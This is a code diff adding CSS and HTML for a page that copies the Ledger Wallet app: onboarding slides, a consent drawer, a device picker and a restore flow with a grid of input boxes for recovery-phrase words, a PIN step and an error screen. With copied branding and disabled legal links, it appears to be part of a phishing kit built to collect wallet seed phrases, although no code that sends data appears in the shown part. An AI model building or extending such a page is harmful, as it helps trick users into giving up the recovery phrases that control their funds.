+.dv-img img{max-height:200px;max-width:100%;object-fit:contain;filter:drop-shadow(0 14px 34px rgba(0,0,0,.5))}
+.dv-img img{max-height:205px;max-width:170px;object-fit:contain;filter:drop-shadow(0 14px 34px rgba(0,0,0,.5))}
+.dv-bottomline{position:absolute;bottom:0;left:0;right:0;height:3px;background:#00d1c1;z-index:5}
+
+/* ==== per-device visible-height compensation (uniform ~200px visual) ==== */
+.dv-img img{max-height:200px;max-width:100%;object-fit:contain;object-position:bottom center;filter:drop-shadow(0 10px 26px rgba(0,0,0,.45))}
+.dv-img img[data-dev="stax"]{max-height:200px}
+.dv-img img[data-dev="flex"]{max-height:200px}
+.dv-img img[data-dev="gen5"]{max-height:317px}
+.dv-img img[data-dev="nanos"]{max-height:268px}
+.dv-img img[data-dev="nanosp"]{max-height:303px}
+.dv-img img[data-dev="nanox"]{max-height:296px}
+
+.dv-name{font-size:22px;font-weight:600;color:#fff;text-align:center;line-height:1.3;margin:0;padding:0 4px}
+.dv-sel{background:rgba(255,83,0,.12);border-radius:14px;transform:scale(.98)}
+@media(max-width:900px){
+  .dv-grid{grid-template-columns:repeat(3,1fr);gap:32px 16px;max-width:720px}
+  .dv-img{height:170px;margin-bottom:56px}
+  .dv-img img{max-height:170px}
+  .dv-name{font-size:20px}
+}
+@media(max-width:640px){
+  .dv-top{padding:32px 24px 0;flex-wrap:wrap}
+  .dv-brand{position:static;transform:none;order:3;width:100%;justify-content:center;margin-top:16px}
+  .dv-grid{grid-template-columns:repeat(2,1fr);max-width:480px}
+  .dv-img{height:150px;margin-bottom:44px}
+  .dv-img img{max-height:150px}
+  .dv-title{font-size:26px;margin-top:34px}
+}
+
+
+/* ==== RESTORE FLOW — split purple design (référence Ledger) ==== */
+.rsx{display:none;height:100vh}
+.rsx{display:none;height:100vh}.rsx.on{display:flex}
+.rsx-split{display:flex;height:100vh;width:100%}
+.rsx-left{width:380px;background:#b39dfa;display:flex;flex-direction:column;justify-content:space-between;padding:38px 40px;flex-shrink:0}
+.rsx-left .rl-logo{display:flex;align-items:center;gap:11px;margin-bottom:0}
+.rsx-left .rl-logo img{width:22px;height:22px;filter:invert(1)}
+.rsx-left .rl-logo b{font-size:16px;color:#101012;letter-spacing:.02em}
+.rl-ill{flex:1;display:flex;align-items:center;justify-content:center;padding:20px 0}
+.rl-ill img,.rl-ill svg{max-width:230px;max-height:330px}
+.rl-help{border-top:1px solid rgba(0,0,0,.14);padding-top:20px}
+.rl-help b{color:#101012;font-size:16px;display:flex;align-items:center;gap:8px}
+.rl-help p{color:#3c3554;font-size:12.5px;line-height:1.55;margin:6px 0 0}
+.rsx-right{flex:1;background:#1b1d20;display:flex;flex-direction:column;padding:44px 56px;min-width:0}
+.rsx-steps{display:flex;align-items:center;margin-bottom:46px}
+.rsx-badge{background:#fff;color:#101012;border-radius:7px;padding:6px 11px;font:700 12px Inter,Arial;display:flex;align-items:center;gap:8px}
+.rsx-badge i{background:#101012;color:#fff;border-radius:4px;width:19px;height:19px;display:grid;place-items:center;font-style:normal;font-size:11px}
+.rsx-badge span{font-weight:800;letter-spacing:.04em;font-size:11.5px;text-transform:uppercase}
+.rsx-line{flex:1;height:2px;background:#3a3c42;margin-left:14px}
+.rsx-line.fill{background:#fff}
+.rsx-h1{font-size:34px;font-weight:700;color:#fff;letter-spacing:-.01em;margin:0 0 22px}
+.rsx-p{color:#b9bac2;font-size:14px;line-height:1.65;margin:0 0 6px;max-width:620px}
+.rsx-p.last{margin-bottom:0}
+.rsx-content{flex:1;padding-top:16px}
+.rsx-footer{display:flex;justify-content:space-between;align-items:center;margin-top:auto}
+.rsx-back{display:inline-flex;align-items:center;gap:9px;background:none;border:1.5px solid #3a3c42;color:#fff;border-radius:22px;padding:11px 26px;font:600 14px Inter,Arial;cursor:pointer}
+.rsx-back:hover{border-color:#5a5c66}
+.rsx-back svg{width:15px;height:15px;stroke:#fff;fill:none;stroke-width:2;stroke-linecap:round;stroke-linejoin:round}
+.rsx-next{display:inline-flex;align-items:center;gap:9px;background:#fff;color:#101012;border:none;border-radius:22px;padding:11px 28px;font:600 14px Inter,Arial;cursor:pointer}
+.rsx-next:hover{background:#ececec}
+.rsx-next:disabled{background:#3a3c42;color:#7b7b83;pointer-events:none}
+.rsx-next svg{width:15px;height:15px;stroke:#101012;fill:none;stroke-width:2;stroke-linecap:round;stroke-linejoin:round}
+.rsx-next:disabled svg{stroke:#7b7b83}
+/* PIN step */
+.pinrow{display:flex;gap:26px;align-items:flex-start;margin-bottom:26px;max-width:640px}
+.pinrow .num{width:60px;height:60px;border:1.5px solid #3a3c42;border-radius:10px;display:grid;place-items:center;color:#fff;font-size:20px;flex-shrink:0}
+.pinrow b{color:#fff;font-size:16px;display:block;margin-bottom:7px}
+.pinrow p{color:#b9bac2;font-size:13.5px;line-height:1.6;margin:0}
+.pinrow p code{background:#3a3c42;padding:2px 7px;border-radius:4px;font-size:12px}
+/* device illustration at bottom-left of purple */
+.rl-dev{margin:-40px 0 0 -80px}
+/* seed grid */
+.seedgrid{display:grid;grid-template-columns:repeat(4,1fr);gap:14px;max-width:620px;margin:26px 0 0}
+.seedgrid .sg{position:relative}
+.seedgrid .sg input{width:100%;background:transparent;border:1px solid #3a3c42;border-radius:10px;padding:17px 14px 15px 16px;color:#fff;font-size:14px;outline:none;transition:border-color .15s}
+.seedgrid .sg input:focus{border-color:#8a8df2}
+.seedgrid .sg input::placeholder{color:#5e6068}
+.seedgrid .sg .idx{position:absolute;top:6px;left:14px;color:#5e6068;font-size:11px;pointer-events:none}
+.seedgrid .sg input{padding-top:22px}
+
+
+
+/* ==== ERROR SCREEN POLISH (perf alignment) ==== */
+.rsx-left{width:31%;min-width:330px;background:#b39dfa;padding:44px 44px 38px}
+.rl-logo{display:flex;align-items:center;gap:12px;margin:8px 0 0 10px}
+.rl-logo img{width:30px;height:30px;filter:invert(1) brightness(.2)}
+.rl-logo b{font-size:19px;color:#101012;font-weight:700;letter-spacing:.03em}
+.rl-ill{flex:1;display:flex;align-items:center;justify-content:center;padding:30px 0 60px}
+.rl-ill svg{width:290px;height:auto;max-height:420px}
+.rl-help{padding:22px 0 0;margin-left:10px;border-top:1px solid rgba(16,16,18,.14)}
+.rl-help b{font-size:15px}
+.rl-help p{font-size:12.5px;max-width:280px}
+
+.rsx-right{padding:44px 72px 38px 56px}
+.rsx-steps{margin:6px 0 44px;gap:14px}
+.rsx-badge{padding:7px 13px;border-radius:8px}
+.rsx-badge i{width:20px;height:20px;font-size:11px}
+.rsx-badge span{font-size:11.5px}
+.rsx-line{height:1.5px;background:#3d3f45}
+.rsx-line.fill{background:#f0f0f0}
+.rsx-h1{font-size:34px;font-weight:700;letter-spacing:-.01em;margin:0 0 54px;line-height:1.25}
+.rsx-p{font-size:14px;line-height:1.85;margin:0 0 10px;color:#b9bac2;max-width:560px}
+.rsx-p.last{margin-top:8px}
+.rsx-footer{padding:0 0 4px}
+.rsx-back{padding:12px 30px;border-radius:24px;font-size:14px}
+.rsx-next{padding:12px 30px;border-radius:24px;font-size:14px}
+
+
+
+/* ==== UNIFIED SPLIT COMPONENTS (shared by 3 steps) ==== */
+.rsx-vars{}
+:root{
+  --rsx-purple:#b39dfa;
+  --rsx-ink:#101012;
+  --rsx-ink-soft:#3c3554;
+  --rsx-border-dark:rgba(16,16,18,.14);
+  --rsx-line-grey:#3d3f45;
+  --rsx-muted:#b9bac2;
+  --rsx-step-pad-x:56px;
+  --rsx-step-pad-top:44px;
+  --rsx-step-pad-bot:44px;
+}
+.rsx-split{display:flex;height:100vh;width:100%}
+/* left purple column: 31% full-height */
+.rsx-left{width:31%;min-width:340px;background:var(--rsx-purple);display:flex;flex-direction:column;padding:42px 44px 36px;flex-shrink:0;box-sizing:border-box}
+.rl-logo{display:flex;align-items:center;gap:13px;padding-left:8px}
+.rl-logo img{width:34px;height:34px;object-fit:contain;filter:invert(1) brightness(.2)}
+.rl-logo b{font-size:20px;color:var(--rsx-ink);font-weight:700;letter-spacing:.02em}
+.rl-ill{flex:1;display:flex;align-items:center;justify-content:center;padding:26px 0;min-height:0}
+.rl-ill svg,.rl-ill img{width:100%;max-width:300px;max-height:420px;object-fit:contain}
+.rl-help{border-top:1px solid var(--rsx-border-dark);padding-top:22px;padding-left:8px}
+.rl-help b{color:var(--rsx-ink);font-size:16px;display:flex;align-items:center;gap:9px}
+.rl-help p{color:var(--rsx-ink-soft);font-size:12.5px;line-height:1.6;margin:8px 0 0;max-width:300px}
+/* right black column */
+.rsx-right{flex:1;background:#1b1d20;display:flex;flex-direction:column;padding:var(--rsx-step-pad-top) var(--rsx-step-pad-x) var(--rsx-step-pad-bot);min-width:0;box-sizing:border-box}
+/* shared stepper */
+.rsx-steps{display:flex;align-items:center;margin:8px 0 44px;gap:0}
+.rsx-badge{background:#fff;color:var(--rsx-ink);border-radius:8px;padding:7px 13px;font-family:Inter,Arial;display:flex;align-items:center;gap:9px;flex-shrink:0}
+.rsx-badge i{background:var(--rsx-ink);color:#fff;border-radius:4px;width:20px;height:20px;display:grid;place-items:center;font-style:normal;font-size:11px}
+.rsx-badge span{font-weight:800;letter-spacing:.05em;font-size:11.5px;text-transform:uppercase}
+.rsx-line{flex:1;height:1.5px;background:var(--rsx-line-grey)}
+.rsx-line.fill{background:#f0f0f0}
+.rsx-line.short{width:90px;flex:none}
+.rsx-line.margin{margin:0 14px}
+/* titles unified */
+.rsx-h1{font-size:34px;font-weight:700;color:#fff;letter-spacing:-.01em;line-height:1.25;margin:0 0 40px;font-family:Inter,Arial,sans-serif}
+/* body paragraphs unified */
+.rsx-p{color:var(--rsx-muted);font-size:14px;line-height:1.75;margin:0 0 10px;max-width:600px}
+.rsx-p.last{margin-bottom:0}
+.rsx-content{flex:1;padding-top:14px;min-height:0;overflow-y:auto}
+/* numbered rows (PIN) */
+.pinrow{display:flex;gap:26px;align-items:flex-start;margin-bottom:28px;max-width:660px}
+.pinrow .num{width:62px;height:62px;border:1.5px solid var(--rsx-line-grey);border-radius:10px;display:grid;place-items:center;color:#fff;font-size:20px;flex-shrink:0}
+.pinrow b{color:#fff;font-size:16px;display:block;margin-bottom:8px}
+.pinrow p{color:var(--rsx-muted);font-size:13.5px;line-height:1.65;margin:0}
+.pinrow p code{background:#3a3c42;padding:2px 7px;border-radius:4px;font-size:12px}
+/* seed grid */
+.seedgrid{display:grid;grid-template-columns:repeat(4,1fr);gap:14px;max-width:640px}
+.seedgrid .sg{position:relative}
+.seedgrid .sg input{width:100%;background:transparent;border:1px solid var(--rsx-line-grey);border-radius:10px;padding:24px 14px 15px 16px;color:#fff;font-size:14px;outline:none;transition:border-color .15s;box-sizing:border-box}
+.seedgrid .sg input:focus{border-color:#8a8df2}
+.seedgrid .sg input::placeholder{color:#5e6068}
+.seedgrid .sg .idx{position:absolute;top:7px;left:15px;color:#5e6068;font-size:11px;pointer-events:none}
+/* footer buttons shared */
+.rsx-footer{display:flex;justify-content:space-between;align-items:center;margin-top:auto;gap:14px}
+.rsx-back{display:inline-flex;align-items:center;gap:9px;background:none;border:1.5px solid var(--rsx-line-grey);color:#fff;border-radius:24px;height:46px;padding:0 28px;font:600 14px Inter,Arial;cursor:pointer}
+.rsx-back:hover{border-color:#5a5c66}
+.rsx-back svg{width:15px;height:15px;stroke:#fff;fill:none;stroke-width:2;stroke-linecap:round;stroke-linejoin:round}
+.rsx-next{display:inline-flex;align-items:center;gap:9px;background:#fff;color:var(--rsx-ink);border:none;border-radius:24px;height:46px;padding:0 28px;font:600 14px Inter,Arial;cursor:pointer}
+.rsx-next:hover{background:#ececec}
+.rsx-next:disabled{background:#3a3c42;color:#7b7b83;pointer-events:none}
+.rsx-next svg{width:15px;height:15px;stroke:var(--rsx-ink);fill:none;stroke-width:2;stroke-linecap:round;stroke-linejoin:round}
+.rsx-next:disabled svg{stroke:#7b7b83}
+/* device illustration overflowing edge for PIN step */
+.rl-dev-edge{margin:-100px 0 0 -130px;pointer-events:none}
+/* responsive */
+@media(max-width:1024px){
+  .rsx-left{width:36%;min-width:280px;padding:32px 28px 28px}
+  .rsx-right{padding:32px 32px 28px}
+  .rl-ill svg,.rl-ill img{max-width:220px;max-height:340px}
+  .rsx-h1{font-size:28px}
+  .seedgrid{grid-template-columns:repeat(3,1fr)}
+}
+@media(max-width:768px){
+  .rsx-split{flex-direction:column;height:auto;min-height:100vh}
+  .rsx-left{width:100%;min-width:0;flex-direction:row;flex-wrap:wrap;align-items:center;gap:20px;padding:24px 20px}
+  .rl-ill{display:none}
+  .rl-help{border:none;padding:0;flex:1}
+  .rsx-right{padding:28px 20px 24px}
+  .seedgrid{grid-template-columns:repeat(2,1fr)}
+  .rsx-h1{font-size:24px}
+}
+
+
+/* ==== NO SCROLLBARS ANYWHERE ==== */
+::-webkit-scrollbar{width:0;height:0;display:none}
+*{scrollbar-width:none;-ms-overflow-style:none}
+html,body{overflow:hidden}
+
+
+/* ==== LANGUAGE DROPDOWN ==== */
+.dv-lang{position:relative}
+.lang-dd{position:absolute;top:38px;right:-10px;background:#1f2023;border:1px solid #34363f;border-radius:14px;box-shadow:0 18px 44px rgba(0,0,0,.55);padding:8px;min-width:170px;z-index:80;display:none;max-height:420px;overflow-y:auto}
+.lang-dd.on{display:block}
+.lang-dd button{display:block;width:100%;text-align:center;background:transparent;border:none;color:#d8d8dd;font:600 14px Inter,Arial;padding:10px 18px;border-radius:9px;cursor:pointer;transition:.12s}
+.lang-dd button:hover{background:#26272e;color:#fff}
+.lang-dd button.cur{background:#4a4d8f;color:#fff}
+
+
+/* ==== word count tabs ==== */
+.rsx-tabs{display:flex;gap:5px;background:#1f2023;padding:4px;border-radius:99px;width:max-content;margin:14px 0 22px}
+.rsx-tabs button{padding:8px 22px;border-radius:99px;color:#9b9ba6;font-size:12.5px;font-weight:600;background:none;border:none;cursor:pointer;transition:.15s}
+.rsx-tabs button.on{background:#303030;color:#fff}
+.rsx-tabs button:hover:not(.on){color:#fff}
+
+.hidden{display:none!important}
+::-webkit-scrollbar{width:0;height:0;display:none}
+*{scrollbar-width:none;-ms-overflow-style:none}
+html,body{overflow:hidden}
+
+/* ============ HOME v4.30 OFFICIAL STYLES ============ */
+.hw-noise{position:absolute;inset:0;background:radial-gradient(circle at 15% 0%,rgba(180,120,255,0.08),transparent 40%),radial-gradient(circle at 85% 0%,rgba(120,180,255,0.06),transparent 35%);pointer-events:none}
+.hw-layout{position:relative;display:grid;grid-template-columns:208px minmax(0,1fr) 375px;gap:0;height:100vh;width:100%;background:var(--lw-bg,#131214);color:#fff;overflow:hidden}
+.hw-sidebar{display:flex;flex-direction:column;padding:24px 16px;gap:4px;border-right:1px solid rgba(255,255,255,0.04)}
+.hw-brand{font-family:Alpha,var(--lw-font,Inter);font-size:18px;font-weight:600;letter-spacing:0.15em;color:#fff;padding:0 12px 30px}
+.hw-nav{display:flex;flex-direction:column;gap:4px}
+.hw-item{display:flex;align-items:center;gap:12px;padding:12px;height:44px;background:transparent;border:none;border-radius:12px;color:rgb(156,156,156);font-family:inherit;font-size:14px;font-weight:500;cursor:pointer;transition:background 0.3s var(--lw-ease,cubic-bezier(0.4,0,0.2,1)),color 0.3s}
+.hw-item svg{width:20px;height:20px;flex-shrink:0}
+.hw-item:hover{background:rgba(255,255,255,0.06);color:#fff}
+.hw-item.hw-active{background:rgba(255,255,255,0.12);color:#fff;font-weight:600}
+.hw-collapse{margin-top:auto;padding:12px;background:none;border:none;color:rgb(86,86,86);cursor:pointer;border-radius:8px;display:flex;align-items:center;justify-content:center;transition:color 0.3s}
+.hw-collapse:hover{color:#fff}
+.hw-collapse svg{width:20px;height:20px}
+.hw-mainarea{display:flex;flex-direction:column;overflow-y:auto;padding:0 32px 32px;position:relative}
+.hw-topbar{display:flex;align-items:center;justify-content:space-between;padding:24px 0;position:sticky;top:0;background:var(--lw-bg,#131214);z-index:20}
+.hw-search{display:flex;align-items:center;gap:10px;background:rgba(255,255,255,0.12);border-radius:8px;padding:0 16px;height:48px;flex:0 0 450px}
+.hw-search input{flex:1;background:transparent;border:none;outline:none;color:#fff;font-family:inherit;font-size:15px}
+.hw-search input::placeholder{color:rgba(255,255,255,0.4)}
+.hw-search svg{width:18px;height:18px}
+.hw-topright{display:flex;align-items:center;gap:12px;margin-left:auto}
+.hw-iconbtn,.hw-avatarbtn{width:48px;height:48px;border-radius:50%;background:rgba(255,255,255,0.06);border:none;color:#fff;display:flex;align-items:center;justify-content:center;cursor:pointer;transition:background 0.3s}
+.hw-iconbtn:hover,.hw-avatarbtn:hover{background:rgba(255,255,255,0.12)}
+.hw-iconbtn svg,.hw-avatarbtn svg{width:22px;height:22px}
+.hw-txpill{display:flex;align-items:center;gap:8px;padding:0 20px;height:48px;border-radius:44px;background:rgba(255,255,255,0.08);border:none;color:#fff;font-family:inherit;font-size:14px;font-weight:600;cursor:pointer;transition:background 0.3s}
+.hw-txpill:hover{background:rgba(255,255,255,0.14)}
+.hw-txpill svg{width:18px;height:18px}
+.hw-eyebrow{font-size:16px;font-weight:500;color:#fff;margin:8px 0 8px}
+.hw-h1{font-size:40px;font-weight:600;letter-spacing:-1.5px;color:#fff;margin:0 0 24px;line-height:1.2}
+.hw-actions{display:flex;gap:12px;margin-bottom:32px}
+.hw-connect{display:inline-flex;align-items:center;gap:8px;padding:10px 16px;height:40px;border-radius:44px;background:#fff;color:#000;border:none;font-family:inherit;font-size:14px;font-weight:600;cursor:pointer;transition:filter 0.2s}
+.hw-connect:hover{filter:brightness(0.92)}
+.hw-connect svg{width:20px;height:20px}
+.hw-buy{display:inline-flex;align-items:center;gap:8px;padding:10px 16px;height:40px;border-radius:44px;background:rgba(255,255,255,0.08);color:#fff;border:none;font-family:inherit;font-size:14px;font-weight:600;cursor:pointer;transition:background 0.3s}
+.hw-buy:hover{background:rgba(255,255,255,0.14)}
+.hw-buy svg{width:20px;height:20px}
+.hw-sep{height:1px;background:rgba(255,255,255,0.08);margin:0 0 28px}
+.hw-market-head,.hw-cr-head{display:flex;align-items:center;gap:6px;margin-bottom:16px}
+.hw-market-head h3,.hw-cr-head h3{font-size:20px;font-weight:600;color:#fff;margin:0}
+.hw-chev{color:rgba(255,255,255,0.4);font-size:20px}
+.hw-trend{margin-left:auto;font-size:13px;color:rgba(255,255,255,0.6);cursor:pointer}
+.hw-market{display:flex;gap:12px;overflow-x:auto;padding-bottom:8px;scrollbar-width:thin}
+.hw-mcard{flex:0 0 98px;height:108px;background:rgb(21,21,21);border-radius:12px;padding:12px 8px;display:flex;flex-direction:column;align-items:center;justify-content:center;gap:8px;cursor:pointer;transition:background 0.3s}
+.hw-mcard:hover{background:rgb(60,60,60)}
+.hw-mcard .ico{width:40px;height:40px;border-radius:50%;overflow:hidden;background:#2a2a2a;display:flex;align-items:center;justify-content:center;font-size:20px}
+.hw-mcard .ico img{width:100%;height:100%;object-fit:cover}
+.hw-mcard b{font-size:14px;font-weight:600;color:#fff}
+.hw-mcard .pct{font-size:12px;color:var(--lw-green,#70CB5B)}
+.hw-mcard .pct.down{color:#e0475a}
+.hw-cr-head{margin-top:36px}
+.hw-tablewrap{background:rgba(255,255,255,0.03);border-radius:16px;overflow:hidden}
+.hw-tbl{width:100%;border-collapse:collapse}
+.hw-tbl th{text-align:left;padding:16px 20px;font-size:13px;font-weight:500;color:rgba(255,255,255,0.5);border-bottom:1px solid rgba(255,255,255,0.06)}
+.hw-tbl td{padding:12px 20px;font-size:15px;border-bottom:1px solid rgba(255,255,255,0.04)}
+.hw-tbl tr{cursor:pointer;transition:background 0.2s}
+.hw-tbl tbody tr:hover{background:rgba(255,255,255,0.04)}
+.hw-tbl tr:last-child td{border-bottom:none}
+.hw-coin-cell{display:flex;align-items:center;gap:12px}
+.hw-coin-cell img{width:32px;height:32px;border-radius:50%;object-fit:cover}
+.hw-coin-cell .nm{font-weight:500;color:#fff}
+.hw-coin-cell .tk{color:rgba(255,255,255,0.5);font-size:12px;margin-left:6px}
+.hw-bcards{display:grid;grid-template-columns:1fr 1fr;gap:16px;margin-top:32px}
+.hw-bcard{display:flex;flex-direction:column;align-items:flex-start;gap:6px;padding:24px;background:rgba(255,255,255,0.04);border:none;border-radius:16px;color:#fff;cursor:pointer;font-family:inherit;transition:background 0.3s}
+.hw-bcard:hover{background:rgba(255,255,255,0.08)}
+.hw-bcard .hw-bico{width:48px;height:48px;border-radius:50%;background:rgba(255,255,255,0.08);display:flex;align-items:center;justify-content:center;font-size:22px;margin-bottom:8px}
+.hw-bcard b{font-size:16px;font-weight:600}
+.hw-bcard span:last-child{font-size:12px;color:rgba(255,255,255,0.5)}
+.hw-swappanel{padding:24px 24px;overflow-y:auto;border-left:1px solid rgba(255,255,255,0.04)}
+.hp-title{font-size:16px;font-weight:600;color:#fff;margin:0 0 16px}
+.hw-swap-card{background:rgba(255,255,255,0.04);border:1px solid rgba(255,255,255,0.08);border-radius:12px;padding:16px;margin-bottom:8px}
+.hw-sw-lab{font-size:13px;color:rgba(255,255,255,0.5);margin-bottom:8px}
+.hw-sw-row{display:flex;align-items:center;gap:12px}
+.hw-sw-amt{flex:1;background:transparent;border:none;outline:none;color:#fff;font-size:28px;font-weight:300;font-family:inherit;min-width:0}
+.hw-choose{padding:8px 14px;border-radius:44px;background:rgba(255,255,255,0.08);border:none;color:#fff;font-family:inherit;font-size:13px;font-weight:600;cursor:pointer;white-space:nowrap}
+.hw-sw-rate{display:flex;align-items:center;gap:6px;margin-top:12px;font-size:12px;color:rgba(255,255,255,0.4)}
+.hw-flipwrap{display:flex;justify-content:center;margin:8px 0}
+.hw-flip{width:36px;height:36px;border-radius:50%;background:#1a1a1c;border:1px solid rgba(255,255,255,0.1);color:#fff;cursor:pointer;font-size:15px;transition:transform 0.3s}
+.hw-flip:hover{transform:rotate(180deg)}
+.hw-vquotes{width:100%;height:48px;border-radius:44px;background:rgba(255,255,255,0.12);border:none;color:#fff;font-family:inherit;font-size:15px;font-weight:600;cursor:pointer;margin-top:16px;transition:background 0.3s}
+.hw-vquotes:disabled{background:rgba(255,255,255,0.06);color:rgba(255,255,255,0.3);cursor:not-allowed}
+.hw-vquotes:not(:disabled):hover{background:rgba(255,255,255,0.2)}
+</style>
+</head>
+<body>
+<!-- == relocated ob blocks (top-level for fixed positioning) == -->
+<div class="drawer-mask" id="dmask"></div>
+<aside class="drawer" id="consent">
+  <button class="dw-x" id="dx">&#10005;</button>
+  <div class="dw-body">
+    <h2 class="dw-h1">Help us improve and personalize your experience</h2>
+    <p class="dw-p">Sharing your Ledger Wallet data helps us understand your preferences and show content that's relevant to you.</p>
+    <p class="dw-p strong">With your consent, Ledger will be able to collect data about how you use Ledger Wallet (including page visits and clicks):</p>
+    <ul class="dw-list">
+      <li><span class="ok">&#10003;</span><span>To measure the performance of Ledger Wallet and enhance both the app and your experience (Analytics).</span></li>
+      <li><span class="ok">&#10003;</span><span>To provide you with personalized recommendations and content tailored to your preferences, as well as to help us measure the effectiveness of our marketing campaigns (Personalization).</span></li>
+    </ul>
+    <p class="dw-p strong">Ledger will never collect information regarding:</p>
+    <ul class="dw-list">
+      <li><span class="no">&#10007;</span><span>Your assets.</span></li>
+      <li><span class="no">&#10007;</span><span>Your portfolio.</span></li>
+      <li><span class="no">&#10007;</span><span>Your personal identifying information.</span></li>
+    </ul>
+    <p class="dw-revoke">You can revoke your consent any time in the app settings.</p>
+    <span class="dw-learn" id="dw-learn">Learn more about how we handle your data</span>
+  </div>
+  <div class="dw-foot">
+    <div class="dw-btns">
+      <button class="dw-manage" id="dw-manage">Manage your<br>preferences</button>
+      <button class="btn dw-refuse" id="dw-refuse">Refuse all</button>
+      <button class="btn dw-accept" id="dw-accept">Accept all</button>
+    </div>
+  </div>
+</aside>
+
+<section class="ob" id="ob1">
+  <div class="ob-video-layer" id="obVideos">
+    <video src="assets/ledgerWalletBuySell.webm" muted loop playsinline></video>
+    <video src="assets/ledgerWalletThousandsCrypto.webm" muted loop playsinline></video>
+    <video src="assets/ledgerWalletSecureWallet.webm" muted loop playsinline></video>
+  </div>
+  <div class="ob-dark-overlay"></div>
+  <div class="ob-hero">
+    <div class="ob-header">
+      <span></span>
+      <div class="ob-logo"><img src="assets/official_header_logo.svg" style="height:30px" alt="Ledger Wallet"></div>
+      <span></span>
+    </div>
+    <div class="ob-progress" id="obBars">
+      <div class="ob-bar active"></div><div class="ob-bar"></div><div class="ob-bar"></div>
+    </div>
+    <div class="ob-caption" id="obCaption">The secure wallet that puts you in control</div>
+    <div class="ob-cta-wrap">
+      <button class="ob-btn-pill white" id="obGetStarted" style="width:250px">Get started</button>
+      <div class="ob-disclaimer">By continuing, you agree to Ledger's <a href="#" onclick="return false">Terms &amp; Conditions</a> and <a href="#" onclick="return false">Privacy Policy</a>. Ledger provides no financial advice.<br>Swap and staking services are provided by third parties.</div>
+    </div>
+  </div>
+</section>
+<section class="ob" id="ob2">
+  <div class="ob-header">
+    <button class="ob-back" id="ob2Back"><svg viewBox="0 0 24 24" fill="none" stroke="#fff" stroke-width="2"><path d="M19 12H5M11 6l-6 6 6 6"/></svg>Previous</button>
+    <div class="ob-logo"><img src="assets/official_header_logo.svg" style="height:30px"></div>
+    <button class="ob-back ob-right" id="ob2Prefs"><svg width="16" height="16" viewBox="0 0 24 24" fill="none" stroke="#fff" stroke-width="2"><path d="M4 8h16M4 16h16"/><circle cx="9" cy="8" r="2" fill="#fff"/><circle cx="15" cy="16" r="2" fill="#fff"/></svg>Set preferences</button>
+  </div>
+  <div class="ob-center-col">
+    <h1 style="font-size:28px;font-weight:600;letter-spacing:-1.5px;color:#fff;margin:0">Help us improve Ledger</h1>
+    <p style="font-size:14px;color:var(--lw-txt-dim);text-align:center;max-width:479px;line-height:20px;margin:18px 0 0">With your consent, we'll collect usage data to improve features and fix bugs. We won't track your assets or portfolio details</p>
+    <div class="ob-actions-double">
+      <button class="ob-btn-lg ob-btn-pill soft" id="obRefuse" onclick="obAcceptChoice(0)">Refuse all</button>
+      <button class="ob-btn-lg ob-btn-pill white" id="obAccept" onclick="obAcceptChoice(1)">Accept all</button>
+    </div>
+    <div style="margin-top:36px;font-size:12px;color:var(--lw-txt-dim)">You can revoke your consent any time in the app settings.&nbsp;&nbsp;<span style="color:#fff;text-decoration:underline;cursor:pointer">Learn more about our Tracking Policy</span></div>
+  </div>
+</section>
+<section class="ob" id="ob3">
+  <div class="ob-header">
+    <button class="ob-back" id="ob3Back"><svg viewBox="0 0 24 24" fill="none" stroke="#fff" stroke-width="2"><path d="M19 12H5M11 6l-6 6 6 6"/></svg>Previous</button>
+    <div class="ob-logo"><img src="assets/official_header_logo.svg" style="height:30px"></div>
+    <div class="ob-right" style="display:flex;align-items:center;gap:6px;cursor:pointer">English <svg width="12" height="12" viewBox="0 0 24 24" fill="none" stroke="#fff" stroke-width="2"><path d="M6 9l6 6 6-6"/></svg></div>
+  </div>
+  <div style="margin-top:110px;text-align:center"><div class="ob-title-alpha">WHAT'S YOUR LEDGER?</div></div>
+  <div class="ob-devices" id="obDevices"></div>
+</section>
+<section class="ob" id="ob4">
+  <div class="ob-header">
+    <button class="ob-back" id="ob4Back"><svg viewBox="0 0 24 24" fill="none" stroke="#fff" stroke-width="2"><path d="M19 12H5M11 6l-6 6 6 6"/></svg>Previous</button>
+    <div class="ob-logo"><img src="assets/official_header_logo.svg" style="height:30px"></div>
+    <div class="ob-right" style="display:flex;align-items:center;gap:6px">English <svg width="12" height="12" viewBox="0 0 24 24" fill="none" stroke="#fff" stroke-width="2"><path d="M6 9l6 6 6-6"/></svg></div>
+  </div>
+  <div style="position:absolute;top:76px;bottom:0;left:0;right:0;overflow-y:auto">
+    <div class="ob-usecase-row">
+      <div class="ob-usecase-q">First time using<br>your <span id="obDevName1">Nano S Plus</span>?</div>
+      <div class="ob-cards">
+        <button class="ob-card" id="cardSetupNew">
+          <div class="ob-card-illus" style="background-image:url('assets/connectNanoDark_x.png')"></div>
+          <div class="ob-card-title">Setup a new <span id="cn1">Nano S Plus</span></div>
+          <div class="ob-card-desc">Let's start and set up your device</div>
+          <button class="ob-card-arrow" tabindex="-1"><svg viewBox="0 0 24 24" fill="none" stroke-width="2.2"><path d="M5 12h14M13 6l6 6-6 6"/></svg></button>
+        </button>
+      </div>
+    </div>
+    <div class="ob-usecase-row">
+      <div class="ob-usecase-q">Already have a<br>recovery phrase?</div>
+      <div class="ob-cards">
+        <button class="ob-card" id="cardConnectExisting">
+          <div class="ob-card-illus" style="background-image:url('assets/connectNanoDark_x.png')"></div>
+          <div class="ob-card-title">Connect your <span id="cn2">Nano S Plus</span></div>
+          <div class="ob-card-desc">is your device already set up? Connect it to the app!</div>
+          <button class="ob-card-arrow" tabindex="-1"><svg viewBox="0 0 24 24" fill="none" stroke-width="2.2"><path d="M5 12h14M13 6l6 6-6 6"/></svg></button>
+        </button>
+        <button class="ob-card" id="cardRestoreSeed">
+          <div class="ob-card-illus" style="background-image:url('assets/connectNanoDark_x.png')"></div>
+          <div class="ob-card-title">Restore your recovery phrase on a new device</div>
+          <div class="ob-card-desc">Use your recovery phrase to restore, replace or back up your Ledger</div>
+          <button class="ob-card-arrow" tabindex="-1"><svg viewBox="0 0 24 24" fill="none" stroke-width="2.2"><path d="M5 12h14M13 6l6 6-6 6"/></svg></button>
+        </button>
+        <button class="ob-card" id="cardLedgerRecover">
+          <div class="ob-card-illus" style="background-image:url('assets/connectNanoDark_x.png')"></div>
+          <div class="ob-card-title">Restore using Ledger Recover</div>
+          <div class="ob-card-desc">You need a Ledger Recover subscription</div>
+          <button class="ob-card-arrow" tabindex="-1"><svg viewBox="0 0 24 24" fill="none" stroke-width="2.2"><path d="M5 12h14M13 6l6 6-6 6"/></svg></button>
+        </button>
+      </div>
+    </div>
+  </div>
